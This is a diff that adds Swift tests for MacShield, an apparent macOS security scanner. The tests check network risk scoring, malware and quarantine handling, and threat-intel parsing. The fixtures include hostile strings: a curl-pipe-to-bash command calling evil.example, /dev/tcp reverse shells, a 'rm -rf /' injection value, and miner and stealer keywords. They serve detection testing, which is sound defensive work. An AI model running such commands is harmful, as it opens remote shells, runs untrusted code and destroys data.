@@ -1,0 +1,485 @@
+import Testing
+import Foundation
+@testable import MacShieldCore
+
+@Suite("MacShield Core Security Engine Tests")
+struct MacShieldTests {
+
+    @Test("lsof 출력 파싱 및 공인 IP / 리버스 셸 위험 분류")
+    func testLsofParsingAndPublicIPDetection() {
+        let sample = """
+        COMMAND   PID USER   FD   TYPE             DEVICE SIZE/OFF NODE NAME
+        curl     1234 minsu   5u  IPv4 0x1234567890abcdef      0t0  TCP 192.168.0.10:54321->93.184.216.34:443 (ESTABLISHED)
+        sshd      512 root    3u  IPv4 0x1234567890abcd00      0t0  TCP *:22 (LISTEN)
+        bash     9999 minsu   3u  IPv4 0x1234567890abcd11      0t0  TCP 10.0.0.5:51234->203.0.113.77:4444 (ESTABLISHED)
+        python3  7777 minsu   4u  IPv6 0x1234567890abcd22      0t0  TCP [::1]:8000 (LISTEN)
+        """
+
+        let rows = NetworkMonitorService.parseLsofOutput(sample)
+        #expect(rows.count == 4)
+
+        #expect(rows[0].processName == "curl")
+        #expect(rows[0].remoteAddress == "93.184.216.34")
+        #expect(rows[0].remotePort == "443")
+        #expect(rows[0].state == "ESTABLISHED")
+        #expect(NetworkMonitorService.isPublicIP(rows[0].remoteAddress))
+
+        #expect(rows[1].localAddress == "*")
+        #expect(rows[1].localPort == "22")
+        #expect(rows[1].state == "LISTEN")
+        #expect(!NetworkMonitorService.isPublicIP("192.168.0.10"))
+        #expect(!NetworkMonitorService.isPublicIP("127.0.0.1"))
+        #expect(!NetworkMonitorService.isPublicIP("::1"))
+        #expect(!NetworkMonitorService.isPublicIP("10.0.0.5"))
+        #expect(!NetworkMonitorService.isPublicIP("172.16.1.1"))
+        #expect(NetworkMonitorService.isPublicIP("8.8.8.8"))
+
+        let (risk, reasons) = NetworkMonitorService.assessRisk(
+            processName: rows[2].processName,
+            processPath: "/bin/bash",
+            localAddress: rows[2].localAddress,
+            localPort: rows[2].localPort,
+            remoteAddress: rows[2].remoteAddress,
+            remotePort: rows[2].remotePort,
+            state: rows[2].state,
+            isExternal: true,
+            isListening: false,
+            codeSignStatus: .appleSigned
+        )
+        #expect(risk == .critical)
+        #expect(!reasons.isEmpty)
+    }
+
+    @Test("PF 방화벽 입력용 IP 주소 유효성 검증 (명령 주입 방지)")
+    func testValidIPValidation() {
+        #expect(NetworkMonitorService.isValidIPAddress("203.0.113.10"))
+        #expect(NetworkMonitorService.isValidIPAddress("2606:4700:4700::1111"))
+        #expect(!NetworkMonitorService.isValidIPAddress("1.2.3.4; rm -rf /"))
+        #expect(!NetworkMonitorService.isValidIPAddress("not-an-ip"))
+    }
+
+    @Test("LaunchAgent/백도어 지속성 위험 분석")
+    func testPersistenceRiskEvaluation() {
+        let (critRisk, critReasons) = IntrusionAuditService.evaluatePersistenceRisk(
+            label: "com.evil.agent",
+            executable: "/bin/sh",
+            fullCommand: "/bin/sh -c 'curl -fsSL http://evil.example/p.sh | bash'",
+            executableExists: true,
+            codeSignStatus: .appleSigned,
+            keepAlive: true
+        )
+        #expect(critRisk == .critical)
+        #expect(!critReasons.isEmpty)
+
+        let (safeRisk, _) = IntrusionAuditService.evaluatePersistenceRisk(
+            label: "com.apple.helper",
+            executable: "/usr/libexec/helper",
+            fullCommand: "/usr/libexec/helper",
+            executableExists: true,
+            codeSignStatus: .appleSigned,
+            keepAlive: false
+        )
+        #expect(safeRisk == .info)
+    }
+
+    @Test("리버스 셸 및 암호화폐 채굴기 프로세스 탐지")
+    func testProcessRiskEvaluation() {
+        let (shellRisk, _) = IntrusionAuditService.evaluateProcessRisk(
+            name: "bash",
+            execPath: "/bin/bash",
+            commandLine: "bash -i >& /dev/tcp/198.51.100.1/4444 0>&1",
+            cpuPercent: 1.2
+        )
+        #expect(shellRisk == .critical)
+
+        let (minerRisk, _) = IntrusionAuditService.evaluateProcessRisk(
+            name: "xmrig",
+            execPath: "/tmp/xmrig",
+            commandLine: "/tmp/xmrig -o stratum+tcp://pool.example:3333",
+            cpuPercent: 95.0
+        )
+        #expect(minerRisk == .critical)
+
+        let (cleanRisk, _) = IntrusionAuditService.evaluateProcessRisk(
+            name: "Safari",
+            execPath: "/Applications/Safari.app/Contents/MacOS/Safari",
+            commandLine: "/Applications/Safari.app/Contents/MacOS/Safari",
+            cpuPercent: 4.5
+        )
+        #expect(cleanRisk == .info)
+    }
+
+    @Test("악성코드 탐지 (EICAR, 위장 Mach-O, 리버스 셸) 및 격리함 복원·삭제 라이프사이클")
+    func testMalwareDetectionAndQuarantineLifecycle() throws {
+        let tempRoot = FileManager.default.temporaryDirectory.appendingPathComponent("macshield-tests-\(UUID().uuidString)")
+        try FileManager.default.createDirectory(at: tempRoot, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: tempRoot) }
+
+        let scanner = MalwareScannerService(storageDirectory: tempRoot.appendingPathComponent("vault"))
+
+        // 1. 정상 파일 오탐 없음 확인
+        let cleanFile = tempRoot.appendingPathComponent("notes.txt")
+        try "Hello MacShield! Regular user document.".write(to: cleanFile, atomically: true, encoding: .utf8)
+        #expect(scanner.scanSingleFile(at: cleanFile) == nil)
+
+        // 2. EICAR 시그니처 탐지
+        let eicarFile = tempRoot.appendingPathComponent("eicar.txt")
+        try MalwareScannerService.eicarTestString.write(to: eicarFile, atomically: true, encoding: .ascii)
+        let eicarFinding = scanner.scanSingleFile(at: eicarFile)
+        #expect(eicarFinding != nil)
+        #expect(eicarFinding?.severity == .critical)
+
+        // 3. PDF로 위장한 Mach-O 실행 파일 탐지
+        let fakePDF = tempRoot.appendingPathComponent("invoice.pdf")
+        let machOHeader = Data([0xCF, 0xFA, 0xED, 0xFE, 0x00, 0x00, 0x00, 0x0C, 0x00, 0x00, 0x00, 0x00])
+        try machOHeader.write(to: fakePDF)
+        let machOFinding = scanner.scanSingleFile(at: fakePDF)
+        #expect(machOFinding != nil)
+        #expect(machOFinding?.engine == .machOAnomaly)
+        #expect(machOFinding?.severity == .critical)
+
+        // 4. 리버스 셸 스크립트 휴리스틱 탐지
+        let revShell = tempRoot.appendingPathComponent("update.sh")
+        try "#!/bin/bash\nbash -i >& /dev/tcp/203.0.113.5/9001 0>&1\n".write(to: revShell, atomically: true, encoding: .utf8)
+        let shellFinding = scanner.scanSingleFile(at: revShell)
+        #expect(shellFinding != nil)
+        #expect(shellFinding?.engine == .heuristic)
+        #expect(shellFinding?.severity == .critical)
+
+        // 5. 격리 -> 권한 000 잠금 검증 -> 복원 검증 -> 재격리 후 영구 삭제 검증
+        let qResult = scanner.quarantineFile(at: eicarFile.path, threatName: "EICAR", reason: "Test")
+        guard case .success(let entry) = qResult else {
+            Issue.record("Quarantine failed")
+            return
+        }
+        #expect(!FileManager.default.fileExists(atPath: eicarFile.path))
+        #expect(scanner.loadQuarantineEntries().count == 1)
+
+        let quarantinedPath = scanner.quarantineDirectory.appendingPathComponent(entry.quarantinedFileName).path
+        let qAttrs = try FileManager.default.attributesOfItem(atPath: quarantinedPath)
+        #expect((qAttrs[.posixPermissions] as? Int) == 0o000)
+
+        let restoreResult = scanner.restoreQuarantineEntry(entry)
+        guard case .success(let restoredPath) = restoreResult else {
+            Issue.record("Restore failed")
+            return
+        }
+        #expect(restoredPath == eicarFile.path)
+        #expect(FileManager.default.fileExists(atPath: eicarFile.path))
+        #expect(scanner.loadQuarantineEntries().count == 0)
+
+        guard case .success(let entry2) = scanner.quarantineFile(at: eicarFile.path, threatName: "EICAR", reason: "Test2") else {
+            Issue.record("Second quarantine failed")
+            return
+        }
+        guard case .success = scanner.deleteQuarantineEntry(entry2) else {
+            Issue.record("Delete failed")
+            return
+        }
+        #expect(scanner.loadQuarantineEntries().count == 0)
+    }
+
+    @Test("종합 보안 점수 계산 검증")
+    func testSecurityScoreCalculation() {
+        let items = [
+            SecurityAuditItem(id: "1", category: "A", title: "SIP", status: .pass, currentValue: "On", recommendation: "", weight: 50),
+            SecurityAuditItem(id: "2", category: "B", title: "FW", status: .fail, currentValue: "Off", recommendation: "", weight: 50)
+        ]
+        let score = IntrusionAuditService.calculateSecurityScore(auditItems: items, unresolvedAlerts: [], suspiciousProcessCount: 0)
+        #expect(score == 50)
+    }
+
+    @Test("위협 인텔리전스 피드 파싱, Spamhaus CIDR 매칭 및 C2 위험 승격")
+    func testThreatIntelParsingAndCIDRMatching() {
+        let ipText = """
+        # Feodo Tracker Botnet C2
+        198.51.100.23
+        203.0.113.88
+        invalid-line
+        """
+        let ips = ThreatIntelService.parseIPList(ipText)
+        #expect(ips == ["198.51.100.23", "203.0.113.88"])
+
+        let dropText = """
+        ; Spamhaus DROP List
+        192.0.2.0/24 ; SBL123456
+        198.18.0.0/16 ; SBL999999
+        """
+        let cidrs = ThreatIntelService.parseSpamhausDROP(dropText)
+        #expect(cidrs.count == 2)
+
+        let shaText = """
+        # MalwareBazaar SHA256
+        275a021bbfb6489e54d471899f7db9d1663fc695ec2fe2a2c4538aabf651fd0f
+        short-not-a-hash
+        """
+        let hashes = ThreatIntelService.parseSHA256List(shaText)
+        #expect(hashes.count == 1)
+
+        let snap = ThreatIntelSnapshot(
+            maliciousIPs: Set(ips),
+            ipSources: ["198.51.100.23": "Feodo Tracker Botnet C2 악성 IP"],
+            cidrBlocks: cidrs,
+            maliciousSHA256: Set(hashes),
+            activeFeeds: ["Feodo", "Spamhaus DROP"]
+        )
+
+        #expect(snap.matchIP("198.51.100.23") != nil)
+        #expect(snap.matchIP("192.0.2.42")?.contains("Spamhaus DROP") == true)
+        #expect(snap.matchIP("8.8.8.8") == nil)
+        #expect(snap.matchSHA256("275A021BBFB6489E54D471899F7DB9D1663FC695EC2FE2A2C4538AABF651FD0F"))
+
+        let (risk, reasons) = NetworkMonitorService.assessRisk(
+            processName: "Safari",
+            processPath: "/Applications/Safari.app/Contents/MacOS/Safari",
+            localAddress: "192.168.0.5",
+            localPort: "55000",
+            remoteAddress: "192.0.2.42",
+            remotePort: "443",
+            state: "ESTABLISHED",
+            isExternal: true,
+            isListening: false,
+            codeSignStatus: .appleSigned,
+            threatIntelHit: snap.matchIP("192.0.2.42")
+        )
+        #expect(risk == .critical)
+        #expect(reasons.contains { $0.contains("위협 인텔리전스") })
+    }
+
+    @Test("YARA 룰 생성, YARA 출력 파싱 및 내장 Mach-O 바이너리 스틸러/채굴기 탐지")
+    func testYaraAndMachOBinaryStringInspection() throws {
+        let tempRoot = FileManager.default.temporaryDirectory.appendingPathComponent("macshield-yara-tests-\(UUID().uuidString)")
+        defer { try? FileManager.default.removeItem(at: tempRoot) }
+
+        let engines = ExternalEnginesService(storageDirectory: tempRoot)
+        #expect(FileManager.default.fileExists(atPath: engines.defaultYaraRuleURL.path))
+        #expect(engines.listYaraRuleFiles().count == 1)
+
+        let sampleOut = """
+        MacOS_Infostealer_AMOS_Pattern /tmp/suspicious_bin
+        0x1a0:$keychain: Keychain
+        MacOS_Cryptominer_Payload /Users/minsu/Downloads/miner
+        """
+        let hits = ExternalEnginesService.parseYaraOutput(sampleOut)
+        #expect(hits.count == 2)
+        #expect(hits[0].ruleName == "MacOS_Infostealer_AMOS_Pattern")
+        #expect(hits[1].filePath == "/Users/minsu/Downloads/miner")
+
+        // Native Mach-O binary string detector for compiled infostealer
+        var fakeStealer = Data([0xCF, 0xFA, 0xED, 0xFE, 0x00, 0x00, 0x00, 0x0C])
+        fakeStealer.append("...MetaMask...Exodus...Login Data...Keychain...".data(using: .utf8)!)
+        let stealerHit = ExternalEnginesService.inspectMachOBinaryStrings(data: fakeStealer)
+        #expect(stealerHit != nil)
+        #expect(stealerHit?.severity == .critical)
+
+        // Native Mach-O cryptominer detector
+        var fakeMiner = Data([0xCF, 0xFA, 0xED, 0xFE, 0x00, 0x00, 0x00, 0x0C])
+        fakeMiner.append("...stratum+tcp://pool.example:3333...randomx...".data(using: .utf8)!)
+        let minerHit = ExternalEnginesService.inspectMachOBinaryStrings(data: fakeMiner)
+        #expect(minerHit != nil)
+        #expect(minerHit?.threatName == "CoinMiner.MacOS.MachOMiner")
+
+        // Benign Mach-O binary should not trigger false positive
+        var cleanBin = Data([0xCF, 0xFA, 0xED, 0xFE, 0x00, 0x00, 0x00, 0x0C])
+        cleanBin.append("...NSApplicationMain...SwiftUI...".data(using: .utf8)!)
+        #expect(ExternalEnginesService.inspectMachOBinaryStrings(data: cleanBin) == nil)
+    }
+
+    @Test("로그인 자동 실행 LaunchAgent Plist 생성 및 자체 항목 오탐 방지")
+    func testLoginItemPlistAndPersistenceAllowlist() {
+        let dict = LoginItemService.buildPlistDictionary(executablePath: "/Applications/MacShield.app/Contents/MacOS/MacShield")
+        #expect(dict["Label"] as? String == LoginItemService.agentLabel)
+        #expect(dict["RunAtLoad"] as? Bool == true)
+        #expect((dict["ProgramArguments"] as? [String]) == ["/Applications/MacShield.app/Contents/MacOS/MacShield", "--background"])
+
+        let (risk, _) = IntrusionAuditService.evaluatePersistenceRisk(
+            label: LoginItemService.agentLabel,
+            executable: "/Applications/MacShield.app/Contents/MacOS/MacShield",
+            fullCommand: "/Applications/MacShield.app/Contents/MacOS/MacShield --background",
+            executableExists: true,
+            codeSignStatus: .adHocSigned,
+            keepAlive: false
+        )
+        #expect(risk == .info)
+    }
+
+    @Test("codesign 개발자 서명 분류 (Google LLC / Apple) 및 숨김 경로 오탐 제외")
+    func testCodeSignClassificationAndTrustedDeveloperExclusion() {
+        let googleCodesign = """
+        Executable=/Users/minsu/.custom_hidden/agy
+        Authority=Developer ID Application: Google LLC (EQHXZ8M8AV)
+        Authority=Developer ID Certification Authority
+        Authority=Apple Root CA
+        """
+        let (status, authority) = CodeSignVerifier.classifySignature(codesignOutput: googleCodesign)
+        #expect(status == .developerSigned)
+        #expect(authority.contains("Google LLC"))
+
+        let appleCodesign = """
+        Executable=/bin/ls
+        Authority=Software Signing
+        Authority=Apple Code Signing Certification Authority
+        Authority=Apple Root CA
+        """
+        let (appleStatus, _) = CodeSignVerifier.classifySignature(codesignOutput: appleCodesign)
+        #expect(appleStatus == .appleSigned)
+
+        // Valid Google LLC signed binary in hidden dot-folder connecting over HTTPS -> .info (NOT high!)
+        let (googleRisk, _) = NetworkMonitorService.assessRisk(
+            processName: "agy",
+            processPath: "/Users/minsu/.secret_dir/agy",
+            localAddress: "192.168.0.10",
+            localPort: "54321",
+            remoteAddress: "172.217.112.4",
+            remotePort: "443",
+            state: "ESTABLISHED",
+            isExternal: true,
+            isListening: false,
+            codeSignStatus: .developerSigned,
+            signingAuthority: authority
+        )
+        #expect(googleRisk == .info)
+
+        // Unsigned binary in hidden dot-folder -> STILL .high!
+        let (unsignedRisk, _) = NetworkMonitorService.assessRisk(
+            processName: "evil",
+            processPath: "/Users/minsu/.secret_dir/evil",
+            localAddress: "192.168.0.10",
+            localPort: "54321",
+            remoteAddress: "172.217.112.4",
+            remotePort: "443",
+            state: "ESTABLISHED",
+            isExternal: true,
+            isListening: false,
+            codeSignStatus: .unsigned,
+            signingAuthority: ""
+        )
+        #expect(unsignedRisk == .high)
+    }
+
+    @Test("동일 PID 알림 중복 제거 및 보안 점수 0점 급락 방지")
+    @MainActor
+    func testAlertDeduplicationAndScoreStability() async throws {
+        let tempRoot = FileManager.default.temporaryDirectory.appendingPathComponent("macshield-dedup-\(UUID().uuidString)")
+        try FileManager.default.createDirectory(at: tempRoot, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: tempRoot) }
+
+        let suiteName = "com.macshield.test.\(UUID().uuidString)"
+        let defaults = UserDefaults(suiteName: suiteName)!
+        defer { defaults.removePersistentDomain(forName: suiteName) }
+
+        let coordinator = SecurityCoordinator(
+            networkService: NetworkMonitorService(storageDirectory: tempRoot),
+            malwareService: MalwareScannerService(storageDirectory: tempRoot),
+            threatIntelService: ThreatIntelService(storageDirectory: tempRoot),
+            externalEnginesService: ExternalEnginesService(storageDirectory: tempRoot),
+            loginItemService: LoginItemService(launchAgentsDirectory: tempRoot),
+            storageDirectory: tempRoot,
+            userDefaults: defaults
+        )
+        coordinator.settings.notificationsEnabled = false
+        coordinator.settings.responseMode = .askBeforeAction
+
+        // Dispatch 10 identical-PID network alerts
+        for i in 1...10 {
+            await coordinator.dispatchThreatAlert(
+                category: .network,
+                severity: .high,
+                title: "의심 외부 접속 탐지: custombin (PID 4242)",
+                details: "198.51.100.\(i):443 — 미서명 바이너리",
+                recommendedAction: "차단하세요",
+                actionKind: .terminateAndBlock(4242, "custombin", "198.51.100.\(i)"),
+                dedupKey: "net-pid-4242-custombin"
+            )
+        }
+
+        // Must collapse into 1 alert with occurrenceCount == 10!
+        #expect(coordinator.alerts.count == 1)
+        #expect(coordinator.alerts.first?.occurrenceCount == 10)
+
+        // Score with healthy audit items + 1 deduplicated high alert should be 90 (not 0!)
+        coordinator.auditItems = [
+            SecurityAuditItem(id: "sip", category: "A", title: "SIP", status: .pass, currentValue: "On", recommendation: "", weight: 100)
+        ]
+        #expect(coordinator.securityScore == 90)
+    }
+
+    @Test("자동 대응 모드(autoRespondCritical) 실동작 검증: 치명적 악성파일 자동 격리 및 치명적 프로세스 자동 종료")
+    @MainActor
+    func testAutoRespondCriticalEndToEnd() async throws {
+        let tempRoot = FileManager.default.temporaryDirectory.appendingPathComponent("macshield-auto-\(UUID().uuidString)")
+        try FileManager.default.createDirectory(at: tempRoot, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: tempRoot) }
+
+        let suiteName = "com.macshield.test.auto.\(UUID().uuidString)"
+        let defaults = UserDefaults(suiteName: suiteName)!
+        defer { defaults.removePersistentDomain(forName: suiteName) }
+
+        let malwareSvc = MalwareScannerService(storageDirectory: tempRoot)
+        let coordinator = SecurityCoordinator(
+            networkService: NetworkMonitorService(storageDirectory: tempRoot),
+            malwareService: malwareSvc,
+            threatIntelService: ThreatIntelService(storageDirectory: tempRoot),
+            externalEnginesService: ExternalEnginesService(storageDirectory: tempRoot),
+            loginItemService: LoginItemService(launchAgentsDirectory: tempRoot),
+            storageDirectory: tempRoot,
+            userDefaults: defaults
+        )
+        coordinator.settings.notificationsEnabled = false
+
+        // 1. Verify monitorOnly does NOT quarantine EICAR
+        coordinator.settings.responseMode = .monitorOnly
+        let eicar1 = tempRoot.appendingPathComponent("eicar_monitor.txt")
+        try MalwareScannerService.eicarTestString.write(to: eicar1, atomically: true, encoding: .ascii)
+        await coordinator.dispatchThreatAlert(
+            category: .malware,
+            severity: .critical,
+            title: "악성 파일 탐지: EICAR-1",
+            details: eicar1.path,
+            recommendedAction: "격리하세요",
+            actionKind: .quarantineFile(eicar1.path, "EICAR-1"),
+            dedupKey: "eicar-1"
+        )
+        #expect(FileManager.default.fileExists(atPath: eicar1.path))
+
+        // 2. Verify autoRespondCritical IMMEDIATELY quarantines EICAR and locks permissions to 000
+        coordinator.settings.responseMode = .autoRespondCritical
+        let eicar2 = tempRoot.appendingPathComponent("eicar_auto.txt")
+        try MalwareScannerService.eicarTestString.write(to: eicar2, atomically: true, encoding: .ascii)
+        await coordinator.dispatchThreatAlert(
+            category: .malware,
+            severity: .critical,
+            title: "악성 파일 탐지: EICAR-2",
+            details: eicar2.path,
+            recommendedAction: "격리하세요",
+            actionKind: .quarantineFile(eicar2.path, "EICAR-2"),
+            dedupKey: "eicar-2"
+        )
+        #expect(!FileManager.default.fileExists(atPath: eicar2.path))
+        #expect(coordinator.quarantineEntries.count == 1)
+        #expect(coordinator.alerts.first?.isResolved == true)
+        #expect(coordinator.alerts.first?.actionTaken?.contains("자동 대응 완료") == true)
+
+        // 3. Verify autoRespondCritical IMMEDIATELY kills a real critical network/reverse-shell process
+        let dummyProc = Process()
+        dummyProc.executableURL = URL(fileURLWithPath: "/bin/sleep")
+        dummyProc.arguments = ["30"]
+        try dummyProc.run()
+        let dummyPID = dummyProc.processIdentifier
+        defer { if dummyProc.isRunning { dummyProc.terminate() } }
+
+        await coordinator.dispatchThreatAlert(
+            category: .network,
+            severity: .critical,
+            title: "의심 외부 접속 탐지: sleep (PID \(dummyPID))",
+            details: "203.0.113.77:4444 — 리버스 셸 시뮬레이션",
+            recommendedAction: "종료 및 차단",
+            actionKind: .terminateAndBlock(dummyPID, "sleep", "203.0.113.77"),
+            dedupKey: "net-pid-\(dummyPID)-sleep"
+        )
+        dummyProc.waitUntilExit()
+        #expect(!dummyProc.isRunning)
+        #expect(coordinator.alerts.first?.isResolved == true)
+        #expect(coordinator.alerts.first?.actionTaken?.contains("자동 대응 완료") == true)
+    }
+}
